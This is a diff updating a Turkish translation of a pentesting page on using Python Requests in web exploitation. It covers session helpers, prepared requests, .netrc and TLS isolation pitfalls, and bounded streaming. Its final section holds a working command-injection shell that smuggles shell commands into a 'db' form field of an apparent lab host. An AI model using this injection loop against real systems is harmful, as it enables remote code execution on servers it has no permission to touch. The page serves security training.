@@ -1,10 +1,11 @@
-# Web Requests
+# <span class="translation-source-anchor" id="web-requests"></span>Web İstekleri
 
 {{#include ../../banners/hacktricks-training.md}}
 
-## Python Requests
+## <span class="translation-source-anchor" id="python-requests"></span>Python İstekleri
 
-Bu örneklerde Requests'in belgelenmiş istek bağımsız değişkenleri, response özellikleri, multipart file tuple'ları ve session'ları kullanılır.<sup>[[1]](#references)</sup> `verify=False` örnekleri TLS sertifikası doğrulamasını devre dışı bırakır ve kontrollü testlerle sınırlandırılmalıdır.<sup>[[1]](#references)</sup>
+Bu örneklerde Requests'in belgelenmiş istek bağımsız değişkenleri, yanıt özellikleri, çok parçalı dosya demetleri ve oturumları kullanılır.<sup>[[1]](#references)</sup> `verify=False` örnekleri TLS sertifika doğrulamasını devre dışı bırakır ve yalnızca kontrollü testlerle sınırlı tutulmalıdır.<sup>[[1]](#references)</sup>
+
 ```python
 import random
 import re
@@ -52,33 +53,35 @@ proxies = {}
 s = requests.Session()
 
 def register(username, password):
-resp = s.post(target + "/register", data={"username":username, "password":password, "submit": "Register"}, proxies=proxies, verify=0)
-return resp
+    resp = s.post(target + "/register", data={"username":username, "password":password, "submit": "Register"}, proxies=proxies, verify=0)
+    return resp
 
 def login(username, password):
-resp = s.post(target + "/login", data={"username":username, "password":password, "submit": "Login"}, proxies=proxies, verify=0)
-return resp
+    resp = s.post(target + "/login", data={"username":username, "password":password, "submit": "Login"}, proxies=proxies, verify=0)
+    return resp
 
 def get_info(name):
-resp = s.post(target + "/projects", data={"name":name, }, proxies=proxies, verify=0)
-guid = re.match('<a href="\/info\/([^"]*)">' + name + '</a>', resp.text)[1]
-return guid
+    resp = s.post(target + "/projects", data={"name":name, }, proxies=proxies, verify=0)
+    guid = re.match('<a href="\/info\/([^"]*)">' + name + '</a>', resp.text)[1]
+    return guid
 
 def upload(guid, filename, data):
-resp = s.post(target + "/upload/" + guid, data={"submit": "upload"}, files={"file":(filename, data)}, proxies=proxies, verify=0)
-guid = re.match('"' + filename + '": "([^"]*)"', resp.text)[1]
-return guid
+    resp = s.post(target + "/upload/" + guid, data={"submit": "upload"}, files={"file":(filename, data)}, proxies=proxies, verify=0)
+    guid = re.match('"' + filename + '": "([^"]*)"', resp.text)[1]
+    return guid
 
 def json_search(guid, search_string):
-resp = s.post(target + "/api/search/" + guid + "/", json={"search":search_string}, headers={"Content-Type": "application/json"}, proxies=proxies, verify=0)
-return resp.json()
+    resp = s.post(target + "/api/search/" + guid + "/", json={"search":search_string}, headers={"Content-Type": "application/json"}, proxies=proxies, verify=0)
+    return resp.json()
 
 def get_random_string(guid, path):
-return ''.join(random.choice(string.ascii_letters) for i in range(10))
+    return ''.join(random.choice(string.ascii_letters) for i in range(10))
 ```
-## Payload kontrolü için hazırlanmış istekler
 
-Bir `PreparedRequest`, gönderilmeden önce son URL'yi, header'ları ve kodlanmış body'yi gösterir. Oturum çerezleri veya authentication uygulanması gerektiğinde, bunu `Request.prepare()` yerine `Session.prepare_request()` ile oluşturun; hazırlanmış akışın environment proxy/CA ayarlarını da dikkate alması gerektiğinde, bunları açıkça `merge_environment_settings()` ile birleştirin.<sup>[[1]](#references)</sup>
+## <span class="translation-source-anchor" id="prepared-requests-for-payload-control"></span>Yük denetimi için hazırlanmış istekler
+
+Bir `PreparedRequest`, gönderilmeden önce son URL'yi, başlıkları ve kodlanmış gövdeyi gösterir. Oturum çerezlerinin veya kimlik doğrulamanın uygulanması gerektiğinde `Session.prepare_request()` ( `Request.prepare()` yerine) ile oluşturun; hazırlanmış akışın ortam proxy/CA ayarlarına da uyması gerektiğinde, bunları `merge_environment_settings()` ile açıkça birleştirin.<sup>[[1]](#references)</sup>
+
 ```python
 s = requests.Session()
 req = requests.Request("POST", url, data=b"role=user")
@@ -91,70 +94,79 @@ r = s.send(prepped, timeout=(3.05, 15), allow_redirects=False, **env)
 print(r.request.headers)
 print(r.request.body)
 ```
-Bu, bir exploit standart dışı encoding gerektirdiğinde veya oluşturulan payload'u `response.request` içinde depolanan request ile karşılaştırırken kullanışlıdır. Bu, bir raw-HTTP primitive değildir: Requests, header'ları büyük/küçük harfe duyarsız bir mapping içinde depolar; bu nedenle aynı adın atanması önceki değerin üzerine yazar. Hatalı request satırları veya [HTTP request-smuggling testleri](../../pentesting-web/http-request-smuggling/README.md) için gereken birbirinden ayrı, yinelenen `Content-Length`/`Transfer-Encoding` alanları için daha düşük seviyeli bir sender kullanın.<sup>[[1]](#references)</sup>
 
-## Session isolation, implicit credentials and TLS state
+Bu, bir istismarın standart dışı kodlama gerektirdiği veya oluşturulan yükü `response.request` içinde saklanan istekle karşılaştırırken kullanışlıdır. Bu, ham HTTP işlemleri için bir araç değildir: Requests başlıkları büyük/küçük harfe duyarsız bir eşlemede saklar; bu nedenle yinelenen bir ad atanırsa önceki değer değiştirilir. [HTTP istek kaçakçılığı testlerinin](../../pentesting-web/http-request-smuggling/README.md) gerektirdiği hatalı istek satırlarını veya birbirinden farklı yinelenen `Content-Length`/`Transfer-Encoding` alanlarını göndermek için düşük seviyeli bir gönderici kullanın.<sup>[[1]](#references)</sup>
 
-Bir session, varsayılan olarak ortam yapılandırmasına güvenir. Açık bir authentication sağlanmazsa Requests, `.netrc` dosyasından Basic credentials alabilir; ayrıca proxy yapılandırmasını ve CA bundle yollarını ortam değişkenlerinden içe aktarabilir. Saldırganın kontrolündeki URL'leri fetch eden script'lerde bu örtük girdileri devre dışı bırakın ve yalnızca amaçlanan lab proxy/CA yapılandırmasını açıkça belirtin. 2.32.4 öncesindeki sürümlerde, kötü amaçlı şekilde oluşturulmuş bir URL verildiğinde yanlış host için `.netrc` credentials seçilebiliyordu; upgrade mümkün değilse `Session.trust_env = False` belgelenmiş workaround'tur.<sup>[[1]](#references)[[4]](#references)</sup>
+## <span class="translation-source-anchor" id="session-isolation-implicit-credentials-and-tls-state"></span>Oturum yalıtımı, örtük kimlik bilgileri ve TLS durumu
+
+Oturum, varsayılan olarak ortam yapılandırmasına güvenir. Açıkça kimlik doğrulama bilgisi sağlanmazsa Requests, `.netrc` dosyasından Basic kimlik bilgileri alabilir; ayrıca ortam değişkenlerinden proxy yapılandırmasını ve CA paketi yollarını içe aktarabilir. Saldırgan denetimindeki URL'leri getiren betiklerde bu örtük girdileri devre dışı bırakın ve yalnızca amaçlanan laboratuvar proxy'sini/CA'sını açıkça yapılandırın. 2.32.4 öncesindeki sürümler, kötü amaçla hazırlanmış bir URL verildiğinde yanlış ana makine için `.netrc` kimlik bilgilerini seçebiliyordu; yükseltmenin mümkün olmadığı durumlarda belgelenmiş geçici çözüm `Session.trust_env = False` kullanmaktır.<sup>[[1]](#references)[[4]](#references)</sup>
+
 ```python
 s = requests.Session()
 s.trust_env = False
 s.verify = "/path/to/lab-ca.pem"  # Prefer a lab CA over verify=False
 s.proxies = {
-"http": "http://127.0.0.1:8080",
-"https": "http://127.0.0.1:8080",
+    "http": "http://127.0.0.1:8080",
+    "https": "http://127.0.0.1:8080",
 }
 ```
-`verify=False` kullanan bir session'ı, doğrulanmış TLS gerektiren session'lardan ayrı tutun. Requests 2.32.0 öncesinde, `verify=False` ile ilk kez açılan bir connection, daha sonra aynı origin'e yapılan ve `verify=True` belirtilen requests'lerde yeniden kullanılabiliyordu; yükseltme bu pool-state sorununu düzeltir, ancak isolation exploit script'lerinin denetlenmesini de kolaylaştırır.<sup>[[5]](#references)</sup>
 
-## Güvenilir exploit döngüleri
+`verify=False` kullanan bir oturumu, doğrulanmış TLS gerektiren oturumlardan ayrı tutun. Requests'in 2.32.0 öncesi sürümlerinde, ilk olarak `verify=False` ile açılan bir bağlantı, bu isteklerde `verify=True` belirtilmiş olsa bile aynı kaynak için daha sonraki isteklerde yeniden kullanılabiliyordu; yükseltme bu havuz durumu sorununu giderir, ancak yalıtım, istismar betiklerinin denetlenmesini de kolaylaştırır.<sup>[[5]](#references)</sup>
 
-Requests'in varsayılan bir timeout'u yoktur. `(connect, read)` timeout'u toplam wall-clock deadline değildir: read bileşeni, client'ın alınan byte'lar arasındaki süre boyunca ne kadar bekleyeceğini sınırlar. Bir target `Location` üzerinde kontrol sahibiyse automatic redirects'i devre dışı bırakın, ardından yeni bir request göndermeden önce her hop'u doğrulayın; redirects etkinse `response.history`'yi inceleyin. Büyük veya hostile responses için `stream=True` kullanın, sınırlı boyuttaki chunk'lar üzerinden iterasyon yapın ve pooled connection'ın serbest bırakılması için response'u bir context manager ile kapatın.<sup>[[1]](#references)</sup>
+## <span class="translation-source-anchor" id="reliable-exploit-loops"></span>Güvenilir istismar döngüleri
+
+Requests varsayılan bir zaman aşımı uygulamaz. `(connect, read)` zaman aşımı, toplam duvar saati süresi için bir son tarih değildir: okuma bileşeni, istemcinin alınan baytlar arasında ne kadar bekleyeceğini sınırlar. Hedef `Location` değerini denetliyorsa otomatik yönlendirmeleri devre dışı bırakın ve yeni bir istek göndermeden önce her adımı doğrulayın; yönlendirmeler etkinse `response.history` değerini inceleyin. Büyük veya güvenilmeyen yanıtlar için `stream=True` kullanın, sınırlı boyutta parçalar halinde yineleyin ve havuzdaki bağlantının serbest bırakılması için yanıtı bir bağlam yöneticisiyle kapatın.<sup>[[1]](#references)</sup>
+
 ```python
 limit = 2 * 1024 * 1024
 body = bytearray()
 
 with s.get(url, timeout=(3.05, 10), allow_redirects=False, stream=True) as r:
-print(r.status_code, r.headers.get("Location"))
-for chunk in r.iter_content(64 * 1024):
-if len(body) + len(chunk) > limit:
-raise ValueError("response exceeds limit")
-body.extend(chunk)
+    print(r.status_code, r.headers.get("Location"))
+    for chunk in r.iter_content(64 * 1024):
+        if len(body) + len(chunk) > limit:
+            raise ValueError("response exceeds limit")
+        body.extend(chunk)
 ```
-## RCE exploit etmek için Python cmd
 
-Komut döngüsü Python'ın `Cmd` sınıfından türetilir; `default` yöntemi tanınmayan komut öneklerini işler, `cmdloop` giriş satırlarını yönlendirir ve `re.DOTALL`, çıkarma deseninin satır sonlarını kapsamasını sağlar.<sup>[[2]](#references)[[3]](#references)</sup>
+## <span class="translation-source-anchor" id="python-cmd-to-exploit-an-rce"></span>RCE istismarı için Python komutu
+
+Komut döngüsü, Python'ın `Cmd` sınıfını alt sınıflandırır; `default` yöntemi tanınmayan komut öneklerini işler, `cmdloop` girdi satırlarını yönlendirir ve `re.DOTALL` çıkarma deseninin satır sonlarını aşmasını sağlar.<sup>[[2]](#references)[[3]](#references)</sup>
+
 ```python
 import requests
 import re
 from cmd import Cmd
 
 class Terminal(Cmd):
-prompt = "Inject => "
+    prompt = "Inject => "
 
-def default(self, args):
-output = RunCmd(args)
-print(output)
+    def default(self, args):
+        output = RunCmd(args)
+        print(output)
 
 def RunCmd(cmd):
-data = { 'db': f'lol; echo -n "MYREGEXP"; {cmd}; echo -n "MYREGEXP2"' }
-r = requests.post('http://10.10.10.127/select', data=data)
-page = r.text
-m = re.search('MYREGEXP(.*?)MYREGEXP2', page, re.DOTALL)
-if m:
-return m.group(1)
-else:
-return 1
+    data = { 'db': f'lol; echo -n "MYREGEXP"; {cmd}; echo -n "MYREGEXP2"' }
+    r = requests.post('http://10.10.10.127/select', data=data)
+    page = r.text
+    m = re.search('MYREGEXP(.*?)MYREGEXP2', page, re.DOTALL)
+    if m:
+        return m.group(1)
+    else:
+        return 1
 
 
 term = Terminal()
 term.cmdloop()
 ```
+
+
+
 ## <span class="translation-source-anchor" id="references"></span>Kaynaklar
 
 - [1] [Requests Geliştirici Arayüzü](https://requests.readthedocs.io/en/stable/api/)
 - [2] [Python `cmd` — Satır tabanlı komut yorumlayıcıları desteği](https://docs.python.org/3/library/cmd.html)
 - [3] [Python `re` — Düzenli ifade işlemleri](https://docs.python.org/3/library/re.html)
-- [4] [Requests, kötü amaçlı URL'ler aracılığıyla `.netrc` kimlik bilgilerinin leak edilmesine karşı savunmasız](https://github.com/psf/requests/security/advisories/GHSA-9hjg-9r4m-mvj7)
-- [5] [Requests `Session` nesnesi, `verify=False` ile ilk istek yapıldıktan sonra istekleri doğrulamıyor](https://github.com/psf/requests/security/advisories/GHSA-9wx4-h78v-vm56)
+- [4] [Requests, kötü amaçlı URL'ler aracılığıyla `.netrc` kimlik bilgilerinin sızmasına karşı savunmasız](https://github.com/psf/requests/security/advisories/GHSA-9hjg-9r4m-mvj7)
+- [5] [Requests `Session` nesnesi, `verify=False` ile ilk isteği yaptıktan sonra istekleri doğrulamaz](https://github.com/psf/requests/security/advisories/GHSA-9wx4-h78v-vm56)
 {{#include ../../banners/hacktricks-training.md}}
